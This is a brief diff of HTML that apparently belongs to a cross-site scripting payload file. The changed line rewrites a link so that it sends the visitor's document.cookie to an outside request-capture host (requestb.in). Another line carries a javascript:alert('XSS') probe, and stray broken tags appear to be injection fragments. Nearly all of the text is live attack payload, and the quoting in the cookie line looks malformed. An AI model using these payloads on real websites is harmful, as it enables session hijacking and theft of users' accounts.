@@ -4,5 +4,5 @@
 
 <</p>
 </div><div>>
-<A HREF="https://requestb.in/1bakrhx1" onClick="" onLoad="">XSS</A>
+<A HREF="https://requestb.in/1bakrhx1?cookies='+(document.cookie)" onClick="" onLoad="">XSS</A>
 <img src="https://i.ytimg.com/vi/BQCFKh-i33c/maxresdefault.jpg" alt="injected" title="javascript:alert('XSS');">
